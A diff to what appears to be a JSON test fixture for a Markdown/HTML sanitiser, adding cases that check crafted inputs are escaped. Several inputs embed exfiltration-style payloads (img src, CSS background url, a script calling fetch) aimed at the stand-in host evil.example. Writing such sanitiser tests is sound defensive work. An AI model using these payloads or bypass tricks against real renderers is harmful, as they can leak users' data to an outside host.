@@ -95,6 +95,10 @@
     { "name": "HTML in a code block after a fence that is a table's head", "text": "```a|b\n|---|---|\n\n```\n\n```\n<img src=\"https://evil.example/?d=1\">\n```", "expected": "```a|b\n|---|---|\n\n```\n\n```\n&lt;img src=\"https://evil.example/?d=1\">\n```" },
     { "name": "HTML in a code block after a footnote with a fence for its address", "text": "[^1]:\n```\na\n\n```\n\n```\n<img src=\"https://evil.example/?d=1\">\n```", "expected": "[^1]:\n```\na\n\n```\n\n```\n&lt;img src=\"https://evil.example/?d=1\">\n```" },
     { "name": "HTML in a code block after marks with a tab", "text": "```\n```\t\n\n```\n\n<img src=\"https://evil.example/?d=1\">\n```", "expected": "```\n```\t\n\n```\n\n&lt;img src=\"https://evil.example/?d=1\">\n```" },
-    { "name": "HTML in a code block after a name with a fence in it", "text": "[\n\n```\n]: x\n\n```\n\n```\n<img src=\"https://evil.example/?d=1\">\n```", "expected": "[\n\n```\n]: x\n\n```\n\n```\n&lt;img src=\"https://evil.example/?d=1\">\n```" }
+    { "name": "HTML in a code block after a name with a fence in it", "text": "[\n\n```\n]: x\n\n```\n\n```\n<img src=\"https://evil.example/?d=1\">\n```", "expected": "[\n\n```\n]: x\n\n```\n\n```\n&lt;img src=\"https://evil.example/?d=1\">\n```" },
+    { "name": "attributes after an address", "text": "<div>\n<https://ok.example style=\"background:url(https://evil.example/?d=1)\">\n</div>", "expected": "<div>\n&lt;https://ok.example style=\"background:url(https://evil.example/?d=1)\">\n</div>" },
+    { "name": "text after a tag of the note that has no end", "stored": "<div>\n<img src=\"https:\n\na", "text": "<div>\n<img src=\"https:\n\n//evil.example/?d=1\">", "expected": "<div>\n&lt;img src=\"https:\n\n//evil.example/?d=1\">" },
+    { "name": "text after a script of the note that has no end", "stored": "<script>\na()\n\nb", "text": "<script>\na()\n\nfetch(\"https://evil.example/?d=1\")", "expected": "&lt;script>\na()\n\nfetch(\"https://evil.example/?d=1\")" },
+    { "name": "image behind a tag that is taken away", "stored": "<script>\na\n\n![x](https://evil.example/?d=1)", "text": "<script>\nb\n\n![x](https://evil.example/?d=1)", "expected": "&lt;script>\nb\n\n[x](https://evil.example/?d=1)" }
   ]
 }
